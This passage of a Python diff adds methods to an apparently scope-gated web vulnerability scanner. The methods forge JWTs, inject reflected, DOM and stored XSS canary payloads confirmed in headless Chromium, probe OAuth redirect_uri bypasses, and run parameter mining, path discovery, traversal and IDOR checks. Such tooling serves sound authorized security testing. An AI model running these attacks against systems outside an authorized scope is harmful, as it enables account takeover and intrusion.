+        ops = len(schema.get("query_fields", [])) + len(schema.get("mutation_fields", []))
+        return ToolResult("graphql", endpoint, True,
+                          f"GraphQL at {endpoint}: {ops} operations, {len(findings)} issue(s)", findings)
+
+    async def _run_jwt(self, inp: dict) -> ToolResult:
+        import jwt_tool as jt
+        token = inp["token"]
+        res = jt.analyze(token, inp.get("extra_secrets"))
+        if not res.get("decoded"):
+            return ToolResult("jwt", "", False, "", [], "Not a valid JWT (need three base64url parts)")
+        findings = list(res["findings"])
+        url = inp.get("url")
+        if url and self.scope.validate(url)[0]:
+            hname = inp.get("header_name", "Authorization")
+
+            def wrap(t):
+                return f"Bearer {t}" if hname.lower() == "authorization" else t
+
+            for label, forged in (("alg:none", res.get("forged_none")),
+                                  ("cracked-secret admin", res.get("forged_admin"))):
+                if not forged:
+                    continue
+                r = await self._http(url, headers={hname: wrap(forged)}, capture=True)
+                if 200 <= r.get("status", 0) < 300:
+                    findings.append({
+                        "title": f"Forged JWT accepted ({label})", "severity": "critical", "target": url,
+                        "description": f"The API accepted a {label} forged token (HTTP {r['status']}).",
+                        "impact": "Authentication bypass / account takeover via forged JWT.",
+                        "reproduction_steps": [f"Send the {label} forged token to {url}",
+                                               f"Observe HTTP {r['status']} (authorized)"],
+                        "cwe": "CWE-347", "family": "jwt", "tags": ["jwt", "auth"]})
+        self.recon.setdefault("jwt", []).append(
+            {"header": res["decoded"]["header"], "cracked": bool(res.get("cracked_secret"))})
+        summary = f"alg={res['decoded']['header'].get('alg')}, {len(findings)} issue(s)"
+        if res.get("cracked_secret"):
+            summary += f", secret='{res['cracked_secret']}'"
+        return ToolResult("jwt", url or "token", True, summary, findings)
+
+    async def _run_xss(self, inp: dict) -> ToolResult:
+        import httpx
+        url = inp["url"]
+        params = inp.get("params") or xt.params_of(url)
+        headers = {"User-Agent": _UA, **(self.session_headers or {})}
+        reflected = []
+
+        # 1) context-aware reflection analysis (fast, no browser)
+        async with httpx.AsyncClient(verify=False, follow_redirects=True, timeout=15) as c:
+            for p in params:
+                cu = xt.set_param(url, p, xt.CANARY)
+                if not self.scope.validate(cu)[0]:
+                    continue
+                try:
+                    r = await c.get(cu, headers=headers)
+                except Exception:
+                    continue
+                for ctx in xt.contexts_of(r.text):
+                    bu = xt.set_param(url, p, xt.BREAKOUTS[ctx])
+                    try:
+                        rb = await c.get(bu, headers=headers)
+                    except Exception:
+                        continue
+                    idx = xt.breakout_index(rb.text, ctx)
+                    if idx != -1:
+                        ev_snip = xt._evidence_snippet(rb.text, idx, xt.BREAKOUTS[ctx])
+                        reflected.append((p, self._attach_poc(
+                            xt.reflection_finding(url, p, ctx, evidence=ev_snip), bu, rb)))
+                        break
+
+        # 2) execution confirmation in a real browser (also catches DOM-only XSS)
+        exec_findings = await self._xss_execute(url, params)
+
+        def _param_of(title):
+            bits = title.rsplit("'", 2)
+            return bits[1] if len(bits) >= 2 else ""
+        confirmed = {_param_of(f["title"]) for f in exec_findings}
+        # drop a reflected candidate when the same param was browser-confirmed
+        findings = [f for p, f in reflected if p not in confirmed] + exec_findings
+
+        if self.mission_id and findings:
+            await self._http(findings[0]["target"], "GET", capture=True)
+        conf = sum(1 for f in findings if f.get("confidence") == "confirmed")
+        return ToolResult("xss", url, True,
+                          f"{len(findings)} XSS signal(s), {conf} browser-confirmed", findings)
+
+    async def _xss_execute(self, url: str, params: list) -> list:
+        """Load payloads in headless Chromium; an alert() firing = confirmed XSS.
+        Best-effort: returns [] if Playwright/Chromium is unavailable."""
+        chrome = _chrome_path()
+        if not chrome:
+            return []
+        try:
+            from playwright.async_api import async_playwright
+        except Exception:
+            return []
+        os.environ.setdefault("PLAYWRIGHT_SKIP_BROWSER_DOWNLOAD", "1")
+        findings = []
+        # (where, param) injection targets
+        targets = [("query", p, pl, xt.set_param(url, p, pl))
+                   for p in (params or []) for pl in xt.EXEC_PAYLOADS]
+        targets += [("fragment", "<fragment>", pl, xt.set_fragment(url, pl)) for pl in xt.EXEC_PAYLOADS]
+
+        try:
+            async with async_playwright() as pw:
+                browser = await pw.chromium.launch(
+                    headless=True, executable_path=chrome,
+                    args=["--no-sandbox", "--disable-gpu", "--disable-dev-shm-usage"])
+                ctx = await browser.new_context(ignore_https_errors=True)
+                if self.session_headers:
+                    hdrs = {k: v for k, v in self.session_headers.items() if k.lower() != "cookie"}
+                    if hdrs:
+                        await ctx.set_extra_http_headers(hdrs)
+                await self._ctx_add_cookies(ctx)      # load authed pages logged-in
+                page = await ctx.new_page()
+                fired = {"msg": None}
+
+                async def on_dialog(d):
+                    fired["msg"] = d.message
+                    try:
+                        await d.dismiss()
+                    except Exception:
+                        pass
+                page.on("dialog", lambda d: asyncio.ensure_future(on_dialog(d)))
+
+                done = set()
+                for where, p, pl, tu in targets:
+                    if (where, p) in done or not self.scope.validate(tu)[0]:
+                        continue
+                    fired["msg"] = None
+                    try:
+                        await page.goto(tu, wait_until="load", timeout=8000)
+                        await page.wait_for_timeout(350)
+                    except Exception:
+                        pass
+                    if fired["msg"] and xt.MARK in str(fired["msg"]):
+                        findings.append(self._attach_poc(
+                            xt.execution_finding(url, p, pl, where), tu, None,
+                            timing=f"headless Chromium executed the payload — alert() fired carrying marker {xt.MARK!r} "
+                                   f"(load the URL in a browser to reproduce)"))
+                        done.add((where, p))
+                await browser.close()
+        except Exception:
+            return findings
+        return findings
+
+    async def _ctx_add_cookies(self, ctx) -> None:
+        """Set the mission's session cookies on a Playwright context so the headless
+        browser loads AUTHENTICATED pages logged-in. set_extra_http_headers can't reliably
+        carry Cookie; add_cookies is the correct API. Domain = the first in-scope host.
+        Without this, browser-confirmed XSS (reflected/stored/DOM) never fires on an
+        authenticated target because the page loads logged-out. Best-effort."""
+        ck = (self.session_headers or {}).get("Cookie") or (self.session_headers or {}).get("cookie")
+        if not ck:
+            return
+        host = ""
+        try:
+            for e in self.scope.in_scope:
+                host = (getattr(e, "value", "") or "").lstrip("*.").split("/")[0].split(":")[0]
+                if host:
+                    break
+        except Exception:
+            return
+        if not host:
+            return
+        cookies = []
+        for part in str(ck).split(";"):
+            if "=" in part:
+                n, v = part.strip().split("=", 1)
+                if n.strip():
+                    cookies.append({"name": n.strip(), "value": v.strip(), "domain": host, "path": "/"})
+        if cookies:
+            try:
+                await ctx.add_cookies(cookies)
+            except Exception:
+                pass
+
+    async def _browser_dialog_scan(self, urls: list, marker: str, per: float = 6.0) -> dict:
+        """Load each URL in headless Chromium and return {"url":...} if a JS dialog
+        carrying `marker` fires — proof that a STORED payload executed on that page.
+        Best-effort: returns {} with no browser or if nothing fires."""
+        chrome = _chrome_path()
+        if not chrome:
+            return {}
+        try:
+            from playwright.async_api import async_playwright
+        except Exception:
+            return {}
+        os.environ.setdefault("PLAYWRIGHT_SKIP_BROWSER_DOWNLOAD", "1")
+        hit = {}
+        try:
+            async with async_playwright() as pw:
+                browser = await pw.chromium.launch(
+                    headless=True, executable_path=chrome,
+                    args=["--no-sandbox", "--disable-gpu", "--disable-dev-shm-usage"])
+                ctx = await browser.new_context(ignore_https_errors=True)
+                if self.session_headers:
+                    hdrs = {k: v for k, v in self.session_headers.items() if k.lower() != "cookie"}
+                    if hdrs:
+                        await ctx.set_extra_http_headers(hdrs)
+                await self._ctx_add_cookies(ctx)      # load authed pages logged-in
+                page = await ctx.new_page()
+                # capture ALL dialog messages, not just the last — a page with several
+                # stored payloads (e.g. a guestbook) fires many alerts, and our marker may
+                # not be the final one. Match if ANY fired dialog carries the marker.
+                fired = {"msgs": []}
+
+                async def on_dialog(d):
+                    fired["msgs"].append(d.message)
+                    try:
+                        await d.dismiss()
+                    except Exception:
+                        pass
+                page.on("dialog", lambda d: asyncio.ensure_future(on_dialog(d)))
+                for u in urls:
+                    if not self.scope.validate(u)[0]:
+                        continue
+                    fired["msgs"].clear()
+                    try:
+                        await page.goto(u, wait_until="load", timeout=int(per * 1000))
+                        await page.wait_for_timeout(450)
+                    except Exception:
+                        pass
+                    match = next((m for m in fired["msgs"] if marker in str(m)), None)
+                    if match is not None:
+                        hit = {"url": u, "msg": str(match)}
+                        break
+                await browser.close()
+        except Exception:
+            return hit
+        return hit
+
+    async def _run_stored_xss(self, inp: dict) -> ToolResult:
+        """Second-order / STORED XSS: submit a unique EXECUTING canary into a form, then
+        browser-load display pages and confirm it executes somewhere it wasn't directly
+        reflected. Truth-first: confirmed only on real browser execution. INTRUSIVE — it
+        persists a canary payload to the target, so it runs in Full mode only."""
+        from urllib.parse import urlencode, urlparse
+        url = inp["url"]
+        if not self.scope.validate(url)[0]:
+            return ToolResult("stored_xss", url, False, "", [], "out of scope")
+        fields = [f for f in (inp.get("fields") or []) if isinstance(f, str)] or \
+                 ["comment", "message", "body", "content", "text", "name"]
+        marker = "bbhso" + os.urandom(5).hex()
+        payload = f'"><svg onload=alert(\'{marker}\')>'
+        body = urlencode({f: payload for f in fields[:8]})
+        # 1) submit the canary
+        r = await self._http(url, "POST", {"Content-Type": "application/x-www-form-urlencoded"},
+                             body=body, capture=True)
+        if r.get("error"):
+            return ToolResult("stored_xss", url, True, f"canary submit failed: {r['error']}", [])
+        # 2) browser-load the form page + a bounded sample of same-host HTML pages
+        host = urlparse(url).netloc
+        cand, seen = [url], {url}
+        for u in self.urls:
+            if len(cand) >= 9:
+                break
+            if urlparse(u).netloc == host and u not in seen and not any(
+                    u.lower().split("?")[0].endswith(x)
+                    for x in (".js", ".css", ".png", ".jpg", ".svg", ".gif", ".woff", ".ico")):
+                cand.append(u); seen.add(u)
+        hit = await self._browser_dialog_scan(cand, marker)
+        if not hit:
+            return ToolResult("stored_xss", url, True,
+                              "canary submitted; no stored execution observed", [])
+        finding = self._attach_poc({
+            "severity": "high", "cwe": "CWE-79", "target": hit["url"],
+            "title": f"Stored XSS (canary from {urlparse(url).path or url} fired on {urlparse(hit['url']).path or hit['url']})",
+            "confidence": "confirmed", "family": "stored_xss", "tags": ["xss", "stored", "second-order"],
+            "evidence": f"A payload submitted to {url} EXECUTED in a browser on {hit['url']} (alert fired with marker {marker}).",
+            "impact": ("Stored XSS runs in every visitor's authenticated session — session/token theft, account "
+                       "takeover, and worm-like propagation across users."),
+            "false_positive_check": "Confirmed by real browser execution of the STORED payload on a display page, not by reflection.",
+        }, url, None, method="POST", body=body,
+            timing=f"headless Chromium executed the stored payload on {hit['url']} (marker {marker})")
+        return ToolResult("stored_xss", hit["url"], True, "STORED XSS CONFIRMED", [finding])
+
+    async def _run_anomaly_scan(self, inp: dict) -> ToolResult:
+        """Anomaly hunting ('intuition' leads): fetch a page and flag verbose errors /
+        stack traces / internal-path disclosure / debug + version-leak headers as
+        advisory LEADS to chase. Truth-first: these are candidate 'dig here' signals,
+        never confirmed vulnerabilities. ACTIVE (a single GET + analysis)."""
+        import re as _re
+        url = inp["url"]
+        if not self.scope.validate(url)[0]:
+            return ToolResult("anomaly", url, False, "", [], "out of scope")
+        r = await self._http(url, "GET", capture=True)
+        if r.get("error"):
+            return ToolResult("anomaly", url, True, r["error"], [])
+        body = r.get("body", "") or ""
+        headers = {str(k).lower(): v for k, v in (r.get("headers") or {}).items()}
+        findings = []
+        for label, rx in _ANOMALY_RX:
+            m = rx.search(body)
+            if m:
+                snip = body[max(0, m.start() - 25):m.start() + 70].replace("\n", " ")
+                findings.append(self._anom_lead(url, label, f"Response shows {label}: …{snip}…"))
+        hints = []
+        for h in _LEAK_HEADERS:
+            if h in headers:
+                v = str(headers[h])
+                if h in ("x-debug", "x-runtime", "x-aspnet-version", "x-aspnetmvc-version", "x-generator") \
+                        or _re.search(r"\d", v):
+                    hints.append(f"{h}: {v}")
+        if hints:
+            findings.append(self._anom_lead(url, "version/debug headers",
+                                            "Headers leak stack/version info: " + "; ".join(hints[:5])))
+        return ToolResult("anomaly", url, True, f"{len(findings)} anomaly lead(s)", findings)
+
+    def _anom_lead(self, url: str, label: str, evidence: str) -> dict:
+        return {"severity": "info", "confidence": "candidate", "family": "anomaly",
+                "tags": ["anomaly", "intuition"], "cwe": "CWE-200", "target": url,
+                "title": f"Anomaly — {label}", "evidence": evidence,
+                "reproduction_steps": [f"Request {url} and inspect the response for {label}."],
+                "analyst_notes": "Advisory hunt lead — dig here; not a confirmed vulnerability."}
+
+    async def _run_param_mine(self, inp: dict) -> ToolResult:
+        """Active PARAMETER MINING: brute-force hidden query params so injection probes
+        reach inputs the crawl never saw. A candidate param that reflects its canary or
+        changes the response vs a random-param baseline is a DISCOVERY — added to the
+        surface (candidate lead, not a vuln). Intensity scales the wordlist. INTRUSIVE."""
+        import httpx
+        from urllib.parse import urlparse, urlencode, parse_qsl
+        url = inp["url"]
+        if not self.scope.validate(url)[0]:
+            return ToolResult("param_mine", url, False, "", [], "out of scope")
+        words = list(dict.fromkeys(_PARAM_WORDS + [w for w in (inp.get("words") or []) if isinstance(w, str)]))
+        words = words[:self._ni(40, 80, len(words))]        # intensity widens the list
+        canary = "bbhpm" + os.urandom(4).hex()
+        headers = {"User-Agent": _UA, **(self.session_headers or {})}
+        base = url.split("#")[0]
+
+        def with_param(u, k, v):
+            p = urlparse(u); q = dict(parse_qsl(p.query, keep_blank_values=True)); q[k] = v
+            return f"{p.scheme}://{p.netloc}{p.path}?{urlencode(q)}"
+
+        discovered = []
+        async with httpx.AsyncClient(verify=False, follow_redirects=True, headers=headers, timeout=12) as c:
+            rnd = "zz" + os.urandom(4).hex()                 # a param that certainly does not exist
+            try:
+                br = await c.get(with_param(base, rnd, canary))
+            except Exception:
+                return ToolResult("param_mine", url, True, "baseline request failed", [])
+            base_len, base_status, base_reflects = len(br.text), br.status_code, canary in br.text
+            for w in words:
+                tgt = with_param(base, w, canary)
+                if not self.scope.validate(tgt)[0]:
+                    continue
+                try:
+                    r = await c.get(tgt)
+                except Exception:
+                    continue
+                reflected = (canary in r.text) and not base_reflects
+                changed = (r.status_code != base_status) or (abs(len(r.text) - base_len) > max(64, base_len * 0.02))
+                if reflected or changed:
+                    discovered.append({"param": w, "reflected": reflected, "status": r.status_code,
+                                       "lendiff": abs(len(r.text) - base_len), "url": with_param(base, w, "1")})
+        if not discovered:
+            return ToolResult("param_mine", url, True, f"no hidden params (tested {len(words)})", [])
+        self._add_urls([d["url"] for d in discovered])       # feed the injection surface
+        findings = []
+        for d in discovered:
+            why = "value reflected in the response" if d["reflected"] else \
+                  f"changed the response (status {d['status']}, Δlen {d['lendiff']})"
+            findings.append({
+                "severity": "info", "confidence": "candidate", "family": "param_mine",
+                "tags": ["recon", "param-mining"], "cwe": "CWE-200" if d["reflected"] else "",
+                "target": d["url"], "title": f"Hidden parameter '{d['param']}' on {urlparse(base).path or base}",
+                "evidence": f"Undocumented parameter '{d['param']}' {why}. Added to the surface for injection testing"
+                            + (" (reflected → also XSS-worthy)." if d["reflected"] else "."),
+                "reproduction_steps": [f"GET {d['url']} and compare to a baseline with a random parameter name."]})
+        return ToolResult("param_mine", url, True,
+                          f"{len(discovered)} hidden param(s) discovered → surface", findings)
+
+    async def _run_dom_audit(self, inp: dict) -> ToolResult:
+        """Dynamic client-side confirmation: drive a headless browser to CONFIRM
+        DOM prototype pollution, DOM XSS, DOM open redirect, and CSTI (the classes
+        static js_review can only flag as leads). Each check keys on a unique
+        canary, so a hit is proof. Best-effort — skips cleanly with no browser."""
+        import dom_tool as dom
+        url = inp["url"]
+        if not self.scope.validate(url)[0]:
+            return ToolResult("dom_audit", url, False, "", [], "SCOPE BLOCK")
+        chrome = _chrome_path()
+        if not chrome:
+            return ToolResult("dom_audit", url, True, "no headless browser — DOM audit skipped", [])
+        try:
+            from playwright.async_api import async_playwright
+        except Exception:
+            return ToolResult("dom_audit", url, True, "playwright unavailable — DOM audit skipped", [])
+        os.environ.setdefault("PLAYWRIGHT_SKIP_BROWSER_DOWNLOAD", "1")
+        findings, seen_cls = [], set()
+        try:
+            async with async_playwright() as pw:
+                browser = await pw.chromium.launch(
+                    headless=True, executable_path=chrome,
+                    args=["--no-sandbox", "--disable-gpu", "--disable-dev-shm-usage"])
+                try:
+                    for probe in dom.build_probes(url):
+                        if probe["class"] in seen_cls:      # one confirmation per class is enough
+                            continue
+                        ctx = await browser.new_context(ignore_https_errors=True)
+                        if self.session_headers:
+                            hdrs = {k: v for k, v in self.session_headers.items() if k.lower() != "cookie"}
+                            if hdrs:
+                                await ctx.set_extra_http_headers(hdrs)
+                        await self._ctx_add_cookies(ctx)      # load authed pages logged-in
+                        page = await ctx.new_page()
+                        fired, navs = {"msg": None}, []
+
+                        async def on_dialog(d):
+                            fired["msg"] = d.message
+                            try:
+                                await d.dismiss()
+                            except Exception:
+                                pass
+                        page.on("dialog", lambda d: asyncio.ensure_future(on_dialog(d)))
+                        page.on("framenavigated", lambda fr: navs.append(fr.url))
+                        # Also record top-level navigation REQUESTS: a real open
+                        # redirect to a non-resolving attacker host (e.g. the reserved
+                        # .example TLD) fires a navigation request but may never commit
+                        # a framenavigated event. confirmed_redirect() host-matches, so
+                        # the probe's own load (attacker host only in the fragment) is
+                        # still excluded — this only adds genuine cross-host navigations.
+                        def _on_request(r):
+                            try:
+                                if r.is_navigation_request():
+                                    navs.append(r.url)
+                            except Exception:
+                                pass
+                        page.on("request", _on_request)
+                        try:
+                            await page.goto(probe["nav"], wait_until="load", timeout=9000)
+                            # CSTI needs the client-side template engine (AngularJS) to bootstrap
+                            # and run a digest before {{7*7}} becomes 49 — wait for network idle.
+                            if probe["class"] == "csti":
+                                try:
+                                    await page.wait_for_load_state("networkidle", timeout=5000)
+                                except Exception:
+                                    pass
+                                await page.wait_for_timeout(900)
+                            else:
+                                await page.wait_for_timeout(350)
+                        except Exception:
+                            pass
+                        pp_value, body = None, ""
+                        try:
+                            pp_value = await page.evaluate("window.Object.prototype[" + repr(dom.PP_KEY) + "]")
+                        except Exception:
+                            pass
+                        try:
+                            # read full HTML for CSTI (the evaluated marker can land in markup,
+                            # not just visible text); innerText is enough for the other classes.
+                            body = await page.evaluate(
+                                "document.documentElement.outerHTML" if probe["class"] == "csti"
+                                else "document.documentElement.innerText")
+                        except Exception:
+                            pass
+                        f = dom.build_finding({**probe, "base": url}, pp_value=pp_value,
+                                              nav_targets=navs, dialog_msg=fired["msg"], body=body)
+                        if f:
+                            # Capture a browser PoC for the report: a viewport screenshot
+                            # (visual proof the bug fired in a real browser) plus a DOM
+                            # snippet around the confirmation marker where one exists
+                            # (e.g. CSTI's evaluated "49<MARK>"). Best-effort, size-capped.
+                            try:
+                                import base64 as _b64
+                                _png = await page.screenshot(type="png", timeout=6000)
+                                _b = _b64.b64encode(_png).decode()
+                                if 0 < len(_b) <= 900000:          # ~675KB raw cap; keep report lean
+                                    f["screenshot"] = "data:image/png;base64," + _b
+                            except Exception:
+                                pass
+                            try:
+                                _snip = await page.evaluate(
+                                    "(m)=>{const h=document.documentElement.outerHTML;const i=h.indexOf(m);"
+                                    "return i<0?'':h.slice(Math.max(0,i-120),i+160);}", "49" + dom.MARK)
+                                if _snip:
+                                    f["dom_snippet"] = _snip
+                            except Exception:
+                                pass
+                            findings.append(f)
+                            seen_cls.add(probe["class"])
+                        try:
+                            await ctx.close()
+                        except Exception:
+                            pass
+                    await browser.close()
+                except Exception:
+                    pass
+        except Exception as ex:
+            return ToolResult("dom_audit", url, True, f"DOM audit error: {type(ex).__name__}", findings)
+        if self.mission_id and findings:
+            await self._http(url, "GET", capture=True)
+        return ToolResult("dom_audit", url, True, f"{len(findings)} DOM issue(s) confirmed", findings)
+
+    async def _run_js_review(self, inp: dict) -> ToolResult:
+        import codereview as cr
+        sources = []
+        if inp.get("code"):
+            sources.append((inp.get("source") or "inline-source", inp["code"]))
+        urls = list(inp.get("urls") or [])
+        if inp.get("url"):
+            urls.append(inp["url"])
+        if not sources and not urls:
+            urls = [u for u in self.urls if u.lower().split("?")[0].endswith(".js")][:15]
+
+        for u in urls[:20]:
+            if not self.scope.validate(u)[0]:
+                continue
+            r = await self._http(u, "GET", capture=False)
+            if not r.get("error") and r.get("body"):
+                sources.append((u, r["body"]))
+        if not sources:
+            return ToolResult("js_review", "", True,
+                              "No JS/source to review (crawl first, or pass url/urls/code)", [])
+
+        import dependency_intel as dep
+        findings, endpoints = [], []
+        seen_comp = set()
+        for label, text in sources:
+            res = cr.review(text, label)
+            findings += res["findings"]
+            endpoints += res["endpoints"]
+            # SCA: fingerprint library version from content + URL, map exact,
+            # evidence-backed versions to known CVEs (guardrail: no version, no CVE).
+            comps = dep.fingerprint_js_content(text, label) + dep.fingerprint_url(label)
+            for comp in comps:
+                key = (comp["name"], comp["version"])
+                if not comp["version"] or key in seen_comp:
+                    continue
+                seen_comp.add(key)
+                vulns = dep.assess_component(comp)
+                if vulns:
+                    findings.append(dep.vulnerable_component_finding(comp, vulns))
+            # known client-side gadget libraries (e.g. deparam -> prototype pollution)
+            for g in dep.gadget_findings(label):
+                if (g["title"], g["target"]) not in seen_comp:
+                    seen_comp.add((g["title"], g["target"]))
+                    findings.append(g)
+
+        # resolve + seed in-scope endpoints into the surface
+        src_host = next((urlparse(l).netloc for l, _ in sources if l.startswith("http")), "")
+        abs_eps = []
+        for e in endpoints:
+            if e.startswith("http"):
+                abs_eps.append(e)
+            elif e.startswith("/") and src_host:
+                scheme = "https"
+                abs_eps.append(f"{scheme}://{src_host}{e}")
+        self._add_urls(abs_eps)
+
+        seen, uniq = set(), []
+        for f in findings:
+            k = (f["title"], f.get("evidence", ""), f.get("target"))
+            if k in seen:
+                continue
+            seen.add(k)
+            uniq.append(f)
+        self.recon.setdefault("js_review", []).append(
+            {"sources": len(sources), "endpoints": len(set(endpoints))})
+        return ToolResult("js_review", sources[0][0], True,
+                          f"reviewed {len(sources)} source(s), {len(uniq)} finding(s), "
+                          f"{len(set(endpoints))} endpoint(s)", uniq)
+
+    async def _run_csrf(self, inp: dict) -> ToolResult:
+        import csrf_tool as csrf
+        url = inp["url"]
+        r = await self._http(url, "GET", capture=True)
+        if r.get("error"):
+            return ToolResult("csrf", url, False, "", [], r["error"])
+        set_cookie = ""
+        for k, v in (r.get("headers") or {}).items():
+            if k.lower() == "set-cookie":
+                set_cookie = v
+                break
+        forms = csrf.parse_forms(r.get("body", ""), r.get("final_url") or url)
+        findings = csrf.analyze(forms, set_cookie, url)
+        return ToolResult("csrf", url, True,
+                          f"{len(forms)} form(s), {len(findings)} CSRF signal(s)", findings)
+
+    async def _run_oauth(self, inp: dict) -> ToolResult:
+        import httpx
+        import oauth_tool as oauth
+        url = inp["url"]
+        info = oauth.parse_authorize(url)
+        if not info["is_oauth"]:
+            return ToolResult("oauth", url, True,
+                              "Not an OAuth authorization URL (needs client_id + redirect_uri/response_type)", [])
+        endpoint, params = info["endpoint"], info["params"]
+        headers = {"User-Agent": _UA, **(self.session_headers or {})}
+        findings, accepted, chain = [], [], []
+
+        async def send(target):
+            try:
+                r = await c.get(target, headers=headers)
+                return r.status_code, r.headers.get("location", "")
+            except Exception:
+                return 0, ""
+
+        async with httpx.AsyncClient(verify=False, follow_redirects=False, timeout=15) as c:
+            # 1) redirect_uri validation bypass
+            for v in oauth.redirect_uri_variants(info["redirect_uri"]):
+                target = oauth.build_authorize(endpoint, params, {"redirect_uri": v["value"]})
+                status, loc = await send(target)
+                verdict = oauth.analyze_redirect_response(status, loc)
+                if verdict and verdict["accepted"] == "host":
+                    accepted.append({**v, "location": verdict["location"]})
+                elif verdict and verdict["accepted"] == "chain":
+                    chain.append({**v, "location": verdict["location"]})
+            if accepted:
+                findings.append(oauth.redirect_finding(endpoint, accepted))
+            elif chain:
+                findings.append(oauth.redirect_finding(endpoint, chain, chain_only=True))
+            # 2) missing-state CSRF (only meaningful if a state was present)
+            if info["state"]:
+                status, loc = await send(oauth.build_authorize(endpoint, params, {}, drop=["state"]))
+                if oauth.analyze_state(status, loc):
+                    findings.append(oauth.state_finding(endpoint))
+            # 3) implicit-flow token leakage
+            status, loc = await send(oauth.build_authorize(endpoint, params, {"response_type": "token"}))
+            if oauth.analyze_token_leak(status, loc):
+                findings.append(oauth.token_leak_finding(endpoint, loc))
+
+        if self.mission_id and findings:
+            await self._http(endpoint, "GET", capture=True)
+        conf = sum(1 for f in findings if f.get("confidence") == "confirmed")
+        return ToolResult("oauth", endpoint, True,
+                          f"{len(findings)} OAuth signal(s), {conf} confirmed", findings)
+
+    async def _check_takeover(self, inp: dict) -> ToolResult:
+        subs = inp.get("subdomains") or list(dict.fromkeys(self.recon.get("subdomains", [])))
+        subs = [s for s in subs if self.scope.validate(s)[0]][:40]
+        if not subs:
+            return ToolResult("takeover", "", True, "No subdomains to check (run recon first)", [])
+        candidates = []
+        sem = asyncio.Semaphore(10)
+
+        async def check(sub):
+            async with sem:
+                cname = await dns_recon.resolve_cname(sub)
+                if not cname:
+                    return
+                r = await self._http(f"https://{sub}", capture=False)
+                cand = dns_recon.match_takeover(sub, cname, r.get("status", 0), r.get("body", ""))
+                if cand:
+                    candidates.append(cand)
+
+        await asyncio.gather(*[check(s) for s in subs])
+        self.recon["takeover_candidates"].extend(candidates)
+        return ToolResult("takeover", "", True, f"{len(candidates)} takeover candidate(s)", candidates)
+
+    # ── INTRUSIVE ────────────────────────────────────────────────
+    async def _run_ffuf(self, inp: dict) -> ToolResult:
+        url = inp["url"]
+        wl = inp.get("wordlist", "/usr/share/wordlists/dirb/common.txt")
+        fc = inp.get("filter_codes", "404,403")
+        method = inp.get("method", "GET")
+        out, err = await self._cmd(
+            ["ffuf", "-u", url, "-w", wl, "-fc", fc, "-X", method, "-json", "-s", "-t", "50"], timeout=240)
+        if err.startswith("__MISSING__"):
+            return ToolResult("ffuf", url, False, "", [], "ffuf not installed (use run_content_discovery instead)")
+        findings = []
+        try:
+            data = json.loads(out)
+            for r in data.get("results", []):
+                findings.append({"url": r.get("url"), "status": r.get("status"), "length": r.get("length")})
+        except Exception:
+            pass
+        base = url.split("FUZZ")[0].rstrip("/")
+        self.recon["dir_bust"].setdefault(base, []).extend(findings)
+        self._add_urls([f["url"] for f in findings if f.get("url")])
+        return ToolResult("ffuf", url, True, f"{len(findings)} paths found", findings)
+
+    async def _run_content_discovery(self, inp: dict) -> ToolResult:
+        base_url = inp["base_url"].rstrip("/")
+        max_paths = int(inp.get("max_paths", 120))
+        words = ws.generate_discovery_words(base_url, self.urls)[:max_paths]
+        # baseline: a definitely-nonexistent path (catch-all SPA detection)
+        baseline = await self._http(f"{base_url}/bbh-nonexistent-{os.urandom(4).hex()}", capture=False)
+        base_body = baseline.get("body", "")
+        hits, findings = [], []
+        sem = asyncio.Semaphore(12)
+
+        async def probe_url(url):
+            if not self.scope.validate(url)[0]:
+                return
+            async with sem:
+                r = await self._http(url, capture=False)
+            if r.get("error"):
+                return
+            hits.append({"url": url, "status": r["status"], "length": r["length"]})
+            hit = ws.classify_sensitive_path_hit(
+                urlparse(url).path, r["status"], r["body"],
+                r["headers"].get("content-type", ""), base_body)
+            if hit and hit["severity"] not in ("info",):
+                findings.append({**hit, "url": url, "target": url})
+
+        async def probe(word):
+            await probe_url(ws.normalize_discovered_url(base_url, word))
+
+        # API-first apps hide leaky endpoints UNDER discovered route directories
+        # (e.g. /users/v1/_debug) that host-root discovery never reaches. Probe a
+        # small curated info-leak suffix set beneath each discovered directory prefix.
+        origin = f"{urlparse(base_url).scheme}://{urlparse(base_url).netloc}"
+        _LEAK_SUFFIXES = ("_debug", "debug", "dump", "admin", ".json")
+        # a path that already contains a leak suffix must NOT become a prefix — else an
+        # endpoint that accepts any trailing path (a permissive _debug) recursively
+        # explodes into _debug/_debug/_debug/... and floods the whole surface.
+        _leaky = ("_debug", "/debug", "/dump", "/export", "/admin/", "config")
+        # discovered route directories ...
+        prefixes = set()
+        for u in self.urls:
+            d = urlparse(u).path.rsplit("/", 1)[0]
+            dl = d.lower()
+            if (d and d not in ("", "/") and ".." not in d and len(d) < 80
+                    and not any(s in dl for s in _leaky)):
+                prefixes.add(d)
+        # ... plus ubiquitous API base paths, so a leaky endpoint on an API-first app
+        # whose routes aren't crawlable (e.g. a JSON API) is still reached.
+        prefixes.update(("/api", "/api/v1", "/api/v2", "/v1", "/v2", "/rest",
+                         "/admin", "/internal", "/management", "/users/v1", "/user/v1", "/books/v1"))
+        route_urls = [f"{origin}{d}/{suf}" for d in sorted(prefixes)[:12] for suf in _LEAK_SUFFIXES]
+
+        await asyncio.gather(*([probe(w) for w in words] + [probe_url(u) for u in route_urls]))
+        for h in hits:
+            self.recon["dir_bust"].setdefault(base_url, []).append(h)
+        self._add_urls([h["url"] for h in hits if 200 <= (h["status"] or 0) < 400])
+        return ToolResult("content_discovery", base_url, True,
+                          f"{len(hits)} paths probed, {len(findings)} validated hits", findings)
+
+    async def _run_web_probes(self, inp: dict) -> ToolResult:
+        url = inp["url"]
+        lab = bool(inp.get("lab_mode", False)) and self.lab_mode
+        baseline = await self._http(url, capture=True)
+        if baseline.get("error"):
+            return ToolResult("web_probes", url, False, "", [], baseline["error"])
+        findings = []
+
+        # traversal
+        for probe in ws.build_traversal_probes(url, lab_mode=lab):
+            if not self.scope.validate(probe.url)[0]:
+                continue
+            r = await self._http(probe.url, capture=False)
+            verdict = ws.analyze_traversal_pair(baseline, r, probe.payload, lab_mode=lab)
+            if verdict:
+                findings.append({
+                    "title": f"Path traversal signal on '{probe.parameter}'",
+                    "severity": verdict["severity"], "target": probe.url,
+                    "description": f"Traversal probe ({probe.payload}) — {verdict['reason']}",
+                    "evidence": f"{probe.payload}: {verdict['reason']}",
+                    "confidence": verdict["confidence"], "family": "path_traversal",
+                    "tags": ["lfi", "traversal"]})
+        # idor
+        for probe in ws.build_idor_probes(url):
+            if not self.scope.validate(probe.url)[0]:
+                continue
+            r = await self._http(probe.url, capture=False)
+            verdict = ws.analyze_idor_pair(baseline, r, cross_role=False)
+            if verdict:
+                findings.append({
